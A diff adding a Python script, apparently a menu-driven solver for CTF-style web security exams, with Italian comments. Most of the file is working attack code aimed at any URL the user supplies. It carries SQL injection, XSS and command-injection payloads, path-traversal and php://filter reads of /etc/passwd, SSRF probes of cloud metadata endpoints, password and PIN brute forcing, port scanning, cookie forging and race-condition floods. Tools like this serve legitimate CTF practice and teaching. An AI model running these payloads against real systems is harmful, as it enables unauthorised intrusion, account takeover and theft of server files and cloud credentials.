@@ -1,0 +1,394 @@
+#!/usr/bin/env python3
+"""
+CySec Exam Solver - risolutore TUI per esercizi di web security (tipo Olicyber).
+Zero installazione: SOLO libreria standard Python 3 (gia' presente su Debian 13).
+
+Uso:
+    ./cysec            # oppure: python3 cysec
+Poi scegli il numero del tool e inserisci l'URL della challenge.
+
+Marcatore FUZZ: nei tool di injection metti 'FUZZ' nel punto dell'URL (o nei
+dati POST) dove vuoi inserire il payload. Es:  http://host/page?id=FUZZ
+"""
+
+import re
+import sys
+import json
+import time
+import base64
+import string
+import socket
+import binascii
+import threading
+import urllib.request
+import urllib.parse
+import urllib.error
+import http.cookiejar
+
+FLAG_RE = re.compile(r'(?:flag|OLI|oli|ctf|CTF|FLAG)\{[^}]+\}')
+ROT13 = str.maketrans(
+    string.ascii_lowercase + string.ascii_uppercase,
+    string.ascii_lowercase[13:] + string.ascii_lowercase[:13]
+    + string.ascii_uppercase[13:] + string.ascii_uppercase[:13],
+)
+
+_cj = http.cookiejar.CookieJar()
+OPENER = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(_cj))
+
+
+def http(url, data=None, method=None, headers=None, timeout=15):
+    """GET/POST mantenendo i cookie. Ritorna (status, headers, body, elapsed_s)."""
+    if isinstance(data, dict):
+        data = urllib.parse.urlencode(data).encode()
+    hdrs = {"User-Agent": "cysec"}
+    hdrs.update(headers or {})
+    if data is not None and "Content-Type" not in hdrs:
+        hdrs["Content-Type"] = "application/x-www-form-urlencoded"
+    req = urllib.request.Request(url, data=data, method=method, headers=hdrs)
+    start = time.time()
+    try:
+        with OPENER.open(req, timeout=timeout) as r:
+            return r.status, dict(r.headers), r.read().decode("utf-8", "replace"), time.time() - start
+    except urllib.error.HTTPError as e:
+        return e.code, dict(e.headers), e.read().decode("utf-8", "replace"), time.time() - start
+    except Exception as e:
+        return None, {}, f"__ERR__ {e}", time.time() - start
+
+
+def show_flag(text):
+    found = sorted(set(FLAG_RE.findall(text)))
+    for f in found:
+        print(f"  [FLAG] {f}")
+    return bool(found)
+
+
+def b64d(s):
+    """base64 / base64url tollerante al padding mancante."""
+    s = s.replace("-", "+").replace("_", "/")
+    return base64.b64decode(s + "=" * (-len(s) % 4))
+
+
+def ask(p):
+    return input(p).strip()
+
+
+# --------------------------------------------------------------------------- #
+#  Tool                                                                        #
+# --------------------------------------------------------------------------- #
+
+SQLI = [
+    "' OR '1'='1", "' OR '1'='1'-- -", "' OR 1=1-- -", "admin'-- -",
+    "') OR ('1'='1", "' UNION SELECT 1-- -", "' UNION SELECT 1,2-- -",
+    "' UNION SELECT 1,2,3-- -",
+]
+
+
+def t_sqli():
+    """SQL injection: auth bypass, union, error, time-based (Basic SQLi, Flags shop)."""
+    url = ask("URL con FUZZ (o form URL per POST): ")
+    data = ask("POST data con FUZZ (vuoto = GET nell'URL): ")
+    base = None
+    for p in SQLI:
+        if data:
+            s, _, b, _ = http(url, data=data.replace("FUZZ", p).encode())
+        else:
+            s, _, b, _ = http(url.replace("FUZZ", urllib.parse.quote(p)))
+        n = len(b)
+        base = n if base is None else base
+        print(f"  [{s} {n:>7}b] {p}")
+        if show_flag(b):
+            print(f"    ^ flag con: {p}")
+            return
+    print("Time-based (SLEEP 5)...")
+    tp = "' AND SLEEP(5)-- -"
+    if data:
+        _, _, _, el = http(url, data=data.replace("FUZZ", tp).encode(), timeout=12)
+    else:
+        _, _, _, el = http(url.replace("FUZZ", urllib.parse.quote(tp)), timeout=12)
+    print(f"  elapsed {el:.1f}s -> {'VULN time-based' if el > 4.5 else 'nessun ritardo'}")
+    # ponytail: payload fissi + match su flag/dimensione/tempo. Per blind a estrazione
+    # carattere-per-carattere o N colonne diverse, aggiungi il payload o usa sqlmap.
+
+
+XSS = [
+    "<script>alert(1)</script>", '"><img src=x onerror=alert(1)>',
+    "'><svg onload=alert(1)>", "javascript:alert(1)",
+]
+
+
+def t_xss():
+    """XSS riflessa: verifica se e quanto il payload torna non filtrato."""
+    url = ask("URL con FUZZ: ")
+    for p in XSS:
+        s, _, b, _ = http(url.replace("FUZZ", urllib.parse.quote(p)))
+        if p in b:
+            print(f"[+] riflesso NON filtrato: {p}")
+        elif p.replace("<", "&lt;") in b or urllib.parse.quote(p) in b:
+            print(f"[*] riflesso ma encodato: {p}")
+    print("Payload per contesto:")
+    print("  tag : <script>alert(1)</script>")
+    print("  attr: \"><img src=x onerror=alert(1)>")
+    print("  js  : '-alert(1)-'")
+
+
+def t_cmdi():
+    """OS command injection: separatori + blind time-based."""
+    url = ask("URL con FUZZ: ")
+    for sep, cmd, mark in [(";", "echo CMDOK", "CMDOK"), ("|", "id", "uid="),
+                           ("&&", "echo OK2", "OK2"), ("`id`", "", "uid=")]:
+        pl = f"{sep}{cmd}" if cmd else sep
+        s, _, b, _ = http(url.replace("FUZZ", urllib.parse.quote(pl)))
+        if mark in b:
+            print(f"[+] command injection con '{sep}': {pl}")
+        if show_flag(b):
+            return
+    print("Blind time-based ('; sleep 5')...")
+    _, _, _, el = http(url.replace("FUZZ", urllib.parse.quote("; sleep 5")), timeout=12)
+    print(f"  elapsed {el:.1f}s -> {'VULN' if el > 4.5 else 'nessun ritardo'}")
+
+
+def t_lfi():
+    """Path traversal / LFI: legge file dal server (FlagDownloader, file disclosure)."""
+    url = ask("URL con FUZZ: ")
+    target = ask("File [/etc/passwd]: ") or "/etc/passwd"
+    pays = [
+        target, "../../../../../.." + target,
+        "....//....//....//....//.." + target,
+        "php://filter/convert.base64-encode/resource=" + target,
+        "php://filter/convert.base64-encode/resource=index.php",
+    ]
+    for p in pays:
+        s, _, b, _ = http(url.replace("FUZZ", urllib.parse.quote(p, safe="")))
+        if re.search(r'root:.*:0:0:', b):
+            print(f"[+] /etc/passwd letto con: {p}")
+            print("\n".join(l for l in b.splitlines() if re.match(r'^[^:]+:.*:\d+:', l)))
+            return
+        m = re.search(r'[A-Za-z0-9+/=]{40,}', b)
+        if m:
+            try:
+                print(f"[*] base64 con '{p}': {b64d(m.group()).decode('utf-8', 'replace')[:200]}")
+            except Exception:
+                pass
+        if show_flag(b):
+            print(f"    ^ con: {p}")
+            return
+    print("[-] niente: cambia profondita' o file target")
+
+
+def t_ssrf():
+    """SSRF: forza il server a richiedere URL interni / metadata cloud."""
+    url = ask("URL con FUZZ: ")
+    for t in ["http://127.0.0.1/", "http://localhost/admin", "file:///etc/passwd",
+              "http://169.254.169.254/latest/meta-data/",
+              "http://metadata.google.internal/computeMetadata/v1/"]:
+        s, _, b, _ = http(url.replace("FUZZ", urllib.parse.quote(t, safe="")))
+        print(f"  [{s}] {t}")
+        if re.search(r'root:.*:0:0:', b) or "meta-data" in b or show_flag(b):
+            print(f"[+] SSRF con: {t}")
+
+
+def t_bruteforce():
+    """Brute force login: dizionario o PIN numerico (Pincode, Password Changer)."""
+    url = ask("Login URL: ")
+    uf = ask("Campo username [username]: ") or "username"
+    pf = ask("Campo password [password]: ") or "password"
+    success = ask("Stringa di successo (vuoto = cerca la flag): ")
+
+    def tryit(u, p):
+        s, _, b, _ = http(url, data={uf: u, pf: p})
+        return (success and success in b) or show_flag(b)
+
+    if (ask("1=dizionario  2=PIN numerico [1]: ") or "1") == "2":
+        u = ask("Username fisso [admin]: ") or "admin"
+        n = int(ask("Cifre PIN [4]: ") or "4")
+        for i in range(10 ** n):
+            p = str(i).zfill(n)
+            if tryit(u, p):
+                print(f"[+] PIN trovato: {p}")
+                return
+        print("[-] non trovato")
+    else:
+        for u in ["admin", "root", "test", "user"]:
+            for p in ["password", "123456", "admin", "Password123!", "root", "toor"]:
+                if tryit(u, p):
+                    print(f"[+] credenziali: {u} / {p}")
+                    return
+        print("[-] non trovato")
+
+
+def t_decoder():
+    """Decoder: base64/hex/url/rot13 + auto-peel base64 annidato (I got magic)."""
+    s = ask("Stringa: ")
+    print("URL     ->", urllib.parse.unquote(s))
+    print("ROT13   ->", s.translate(ROT13))
+    print("B64 enc ->", base64.b64encode(s.encode()).decode())
+    try:
+        print("HEX dec ->", binascii.unhexlify(re.sub(r'\s', '', s)).decode("utf-8", "replace"))
+    except Exception:
+        print("HEX dec -> (non valido)")
+    try:
+        print("B64 dec ->", b64d(s).decode("utf-8", "replace"))
+    except Exception:
+        print("B64 dec -> (non valido)")
+
+    cur, chain = s, []
+    for _ in range(15):
+        try:
+            d = b64d(cur).decode("utf-8", "replace")
+            if not d or d == cur or not all(c in string.printable for c in d):
+                break
+            chain.append(d)
+            cur = d
+        except Exception:
+            break
+    if len(chain) > 1:
+        print("Auto base64 peel:", " -> ".join(chain))
+    for x in [s, urllib.parse.unquote(s), s.translate(ROT13)] + chain:
+        show_flag(x)
+
+
+def t_scan():
+    """Port scan TCP connect su porte comuni (solo stdlib socket)."""
+    host = ask("Host/IP: ")
+    print(f"Scansione {host}...")
+    for p in [21, 22, 25, 80, 443, 3000, 3306, 5000, 5432, 6379, 8000, 8080, 8443]:
+        s = socket.socket()
+        s.settimeout(1.0)
+        if s.connect_ex((host, p)) == 0:
+            print(f"  [+] {p} aperta")
+        s.close()
+
+
+def t_recon():
+    """Recon/info-disclosure: header, cookie, commenti, path, metodi (challenge facili)."""
+    url = ask("URL: ")
+    s, h, b, _ = http(url)
+    print(f"[{s}] header rilevanti:")
+    for k in ("Server", "X-Powered-By", "Location", "Set-Cookie", "WWW-Authenticate"):
+        if k in h:
+            print(f"  {k}: {h[k]}")
+    for c in re.findall(r'<!--(.*?)-->', b, re.S):
+        print(f"  commento: <!--{c.strip()}-->")
+    for hid in re.findall(r'<input[^>]*type=["\']hidden["\'][^>]*>', b, re.I):
+        print(f"  hidden: {hid}")
+    base = url if url.endswith("/") else url + "/"
+    for p in ["robots.txt", "sitemap.xml", ".git/HEAD", ".env", "flag", "flag.txt",
+              "admin", "backup", "index.php.bak"]:
+        full = urllib.parse.urljoin(base, p)
+        ss, _, bb, _ = http(full)
+        if ss and ss != 404:
+            print(f"  [{ss}] {full}")
+            show_flag(bb)
+    _, oh, _, _ = http(url, method="OPTIONS")
+    if "Allow" in oh:
+        print(f"  Allow: {oh['Allow']}")
+    if not show_flag(b):
+        print("[-] nessuna flag diretta: ispeziona header/commenti/path sopra")
+
+
+def _show_jwt(tok, ind=""):
+    parts = tok.split(".")
+    if len(parts) < 2:
+        print(ind + "(non e' un JWT)")
+        return
+    for lab, pt in (("header", parts[0]), ("payload", parts[1])):
+        try:
+            print(f"{ind}JWT {lab}: {json.loads(b64d(pt))}")
+        except Exception:
+            print(f"{ind}JWT {lab}: (decodifica fallita)")
+
+
+def t_cookie():
+    """Cookie/sessione/JWT: ispeziona, decodifica e riforgia (Cookie Monster, Admin's secret)."""
+    url = ask("URL: ")
+    s, h, b, _ = http(url)
+    print("Set-Cookie:", h.get("Set-Cookie", "(nessuno)"))
+    for c in _cj:
+        print(f"- {c.name} = {c.value}")
+        if re.match(r'^[\w-]+\.[\w-]+\.', c.value):
+            _show_jwt(c.value, "    ")
+        else:
+            try:
+                print("    base64 ->", b64d(c.value).decode("utf-8", "replace"))
+            except Exception:
+                pass
+    if ask("Forgiare un cookie e rifare la richiesta? [s/N]: ").lower() == "s":
+        name = ask("nome: ")
+        val = ask("valore (es. true / admin / base64): ")
+        s, _, b, _ = http(url, headers={"Cookie": f"{name}={val}"})
+        print(f"[{s}] con {name}={val}")
+        if not show_flag(b):
+            print("[-] nessuna flag: prova base64 di {\"admin\":true} (tool Decoder)")
+    # ponytail: forgia cookie in chiaro; un JWT firmato HS256 debole va crackato a parte.
+
+
+def t_race():
+    """Race condition / timing: spara N richieste simultanee (A TOO small reminder, ...)."""
+    url = ask("URL: ")
+    data = ask("POST data (vuoto = GET): ")
+    n = int(ask("Richieste simultanee [20]: ") or "20")
+    body = data.encode() if data else None
+    results, barrier = [], threading.Barrier(n)
+
+    def worker():
+        barrier.wait()  # allinea la partenza per massimizzare la contemporaneita'
+        s, _, b, _ = http(url, data=body)
+        results.append((s, b))
+
+    ts = [threading.Thread(target=worker) for _ in range(n)]
+    for t in ts:
+        t.start()
+    for t in ts:
+        t.join()
+
+    codes = {}
+    seen = set()
+    for s, b in results:
+        codes[s] = codes.get(s, 0) + 1
+        seen.add(b)
+        show_flag(b)
+    print(f"Status: {codes}  |  risposte distinte: {len(seen)}")
+    if len(seen) > 1:
+        print("[*] risposte diverse -> possibile race condition sfruttabile")
+    # ponytail: Barrier allinea lo start ma l'ordine d'arrivo resta a carico della rete;
+    # per finestre strette (single-packet attack) serve uno strumento come Turbo Intruder.
+
+
+TOOLS = [
+    ("SQL Injection", t_sqli),
+    ("XSS riflessa", t_xss),
+    ("Command Injection", t_cmdi),
+    ("File Disclosure / LFI / Path Traversal", t_lfi),
+    ("SSRF", t_ssrf),
+    ("Brute Force / Credential Guessing", t_bruteforce),
+    ("Decoder / Encoder", t_decoder),
+    ("Network Scan (TCP)", t_scan),
+    ("Recon / Information Disclosure", t_recon),
+    ("Cookie / Session / JWT", t_cookie),
+    ("Race Condition / Timing", t_race),
+]
+
+
+def menu():
+    while True:
+        print("\n=== CySec Exam Solver ===")
+        for i, (name, _) in enumerate(TOOLS, 1):
+            print(f"  {i:>2}. {name}")
+        print("   0. Esci")
+        c = ask("> ")
+        if c in ("0", ""):
+            break
+        if c.isdigit() and 1 <= int(c) <= len(TOOLS):
+            try:
+                TOOLS[int(c) - 1][1]()
+            except (KeyboardInterrupt, EOFError):
+                print("\n(interrotto)")
+        else:
+            print("scelta non valida")
+
+
+if __name__ == "__main__":
+    try:
+        menu()
+    except (KeyboardInterrupt, EOFError):
+        print()
